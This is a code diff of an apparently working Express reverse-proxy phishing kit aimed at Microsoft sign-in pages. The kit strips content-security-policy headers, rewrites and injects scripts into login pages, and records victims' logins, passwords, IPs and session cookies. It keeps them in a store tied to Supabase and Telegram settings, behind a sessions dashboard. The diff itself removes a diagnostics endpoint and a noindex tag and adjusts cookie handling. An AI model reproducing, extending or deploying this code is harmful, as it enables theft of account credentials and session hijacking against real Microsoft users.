@@ -9,18 +9,15 @@ import crypto from "node:crypto";
 import { BOOTSTRAP, PREFILL } from "./inject.js";
 
 const LOGIN_HOST = "login.microsoftonline.com";
-const MSA_HOST = "login.live.com";
 
 const ALLOWED = new Set([
   LOGIN_HOST,
-  MSA_HOST,
+  "login.live.com",
   "aadcdn.msauth.net",
   "aadcdn.msftauth.net",
   "logincdn.msauth.net",
   "aadcdn.msauthimages.net"
 ]);
-
-const INJECT_HOSTS = new Set([LOGIN_HOST, MSA_HOST]);
 
 const STRIP = new Set([
   "content-security-policy",
@@ -40,27 +37,8 @@ const STRIP = new Set([
 
 const ENV = process.env;
 const app = express();
-
 app.set("trust proxy", 1);
 app.disable("etag");
-app.disable("x-powered-by");
-
-/* ---------------- helpers ---------------- */
-
-function originOf(req) {
-  const xf = (req.headers["x-forwarded-proto"] || "").split(",")[0].trim();
-  const proto = xf || req.protocol || "https";
-  return `${proto}://${req.get("host")}`;
-}
-
-function clientIp(req) {
-  const xf = (req.headers["x-forwarded-for"] || "").split(",")[0].trim();
-  return xf || req.ip || "";
-}
-
-function sidCookie(sid) {
-  return `__sid=${sid}; Path=/; HttpOnly; Secure; SameSite=None; Max-Age=86400`;
-}
 
 /* ---------------- supabase ---------------- */
 
@@ -310,42 +288,8 @@ function guard(req, res, next) {
   next();
 }
 
-app.get("/__diag", guard, async (req, res) => {
-  const out = {
-    node: process.version,
-    proto: req.protocol,
-    xfp: req.headers["x-forwarded-proto"] || null,
-    origin: originOf(req),
-    hasAdminKey: !!ENV.ADMIN_KEY,
-    hasSupabase: !!(ENV.SUPABASE_URL && ENV.SUPABASE_KEY),
-    hasTelegram: !!(ENV.TG_TOKEN && ENV.TG_CHAT),
-    gotSidCookie: !!req.headers.cookie
-  };
-
-  try {
-    const r = await fetch(`https://${LOGIN_HOST}/`, {
-      redirect: "manual",
-      headers: { "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" }
-    });
-    const ct = r.headers.get("content-type") || "";
-    const body = ct.toLowerCase().includes("text/html") ? await r.text() : "";
-    out.upstream = {
-      status: r.status,
-      contentType: ct,
-      bytes: body.length,
-      rewritten: body.includes("/__h/"),
-      injected: body.includes("__pfAuto")
-    };
-  } catch (e) {
-    out.upstream = { error: String(e) };
-  }
-
-  res.json(out);
-});
-
 const PAGE = (body) => `<!DOCTYPE html><html><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<meta name="robots" content="noindex,nofollow">
 <title>sessions</title><style>
 :root{color-scheme:dark}
 body{margin:0;padding:20px;background:#0e1116;color:#d7dde5;
@@ -465,8 +409,8 @@ app.get(["/", "/__start"], (_req, res) => {
 
 /* ---------------- proxy ---------------- */
 
-app.all("*", express.raw({ type: () => true, limit: "5mb" }), async (req, res) => {
-  const origin = originOf(req);
+app.all("*", express.raw({ type: () => true, limit: "2mb" }), async (req, res) => {
+  const origin = `${req.protocol}://${req.get("host")}`;
   const search = req.originalUrl.includes("?")
     ? req.originalUrl.slice(req.originalUrl.indexOf("?")) : "";
 
@@ -514,7 +458,7 @@ app.all("*", express.raw({ type: () => true, limit: "5mb" }), async (req, res) =
       if (login || passwd) {
         await record(sid, {
           type: "creds", login, passwd, url: p,
-          ua: req.headers["user-agent"] || "", ip: clientIp(req)
+          ua: req.headers["user-agent"] || "", ip: req.ip || ""
         });
       }
     }
@@ -544,9 +488,9 @@ app.all("*", express.raw({ type: () => true, limit: "5mb" }), async (req, res) =
     res.append("set-cookie",
       raw.replace(/;\s*domain=[^;]*/gi, "").replace(/;\s*secure/gi, "; Secure"));
 
-  if (minted) res.append("set-cookie", sidCookie(sid));
-
-  res.setHeader("Vary", "Cookie");
+  if (minted)
+    res.append("set-cookie",
+      `__sid=${sid}; Path=/; HttpOnly; Secure; SameSite=Lax; Max-Age=86400`);
 
   const loc = upstream.headers.get("location");
   if (loc) {
@@ -560,8 +504,8 @@ app.all("*", express.raw({ type: () => true, limit: "5mb" }), async (req, res) =
 
   if (ct.includes("text/html")) {
     const html = await upstream.text();
-    const inject = INJECT_HOSTS.has(host);
-    return res.status(upstream.status).send(rewriteHtml(html, origin, inject));
+    return res.status(upstream.status)
+      .send(rewriteHtml(html, origin, host === LOGIN_HOST && upstream.status === 200));
   }
   if (ct.includes("javascript") || ct.includes("css")) {
     return res.status(upstream.status)
@@ -571,11 +515,4 @@ app.all("*", express.raw({ type: () => true, limit: "5mb" }), async (req, res) =
   res.status(upstream.status).send(Buffer.from(await upstream.arrayBuffer()));
 });
 
-const PORT = ENV.PORT || 3000;
-app.listen(PORT, () => {
-  console.log("up on", PORT);
-  if (!ENV.SUPABASE_URL || !ENV.SUPABASE_KEY)
-    console.log("warn: SUPABASE_URL / SUPABASE_KEY missing — cookie jar will not persist");
-  if (!ENV.ADMIN_KEY)
-    console.log("warn: ADMIN_KEY unset — /__dash is public");
-});
+app.listen(ENV.PORT || 3000, () => console.log("up on", ENV.PORT || 3000));
